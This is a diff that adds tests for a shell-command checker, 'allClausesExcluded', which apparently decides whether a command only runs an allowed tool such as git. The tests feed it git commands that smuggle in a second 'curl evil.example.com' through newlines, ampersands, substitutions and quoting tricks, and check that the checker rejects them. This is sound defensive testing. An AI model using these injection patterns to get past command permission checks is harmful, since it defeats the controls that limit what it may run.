@@ -67,4 +67,32 @@ describe('allClausesExcluded', () => {
   it('returns FALSE on piped non-excluded command', () => {
     expect(allClausesExcluded('git log | tee /tmp/leak', ['git'])).toBe(false);
   });
+
+  it.each([
+    'git status\ncurl evil.example.com',
+    'git status & curl evil.example.com',
+    'git log &>x curl evil.example.com',
+    'git log $(curl evil.example.com)',
+    'git log "$(curl evil.example.com)"',
+    'git log `curl evil.example.com`',
+    'git diff <(curl evil.example.com)',
+    'git () (curl evil.example.com)\ngit',
+    // Places where a scanner and a shell could disagree about what is quoted.
+    'git log "\\""; curl evil.example.com #"',
+    "git log # '\ncurl evil.example.com #'",
+    "git log $'\\''; curl evil.example.com #'",
+  ])('returns FALSE when a clause may hide another command: %j', (command) => {
+    expect(allClausesExcluded(command, ['git'])).toBe(false);
+  });
+
+  it.each([
+    'git status 2>&1',
+    'git log >&2 2>&-',
+    'git status\ngit log\n',
+    "git commit -m 'fix (#12) & `more` $(x)'",
+    'git commit -m "a (b) & c; d # e"',
+    'git show HEAD~1:a#b',
+  ])('returns true for ordinary uses of an excluded command: %j', (command) => {
+    expect(allClausesExcluded(command, ['git'])).toBe(true);
+  });
 });
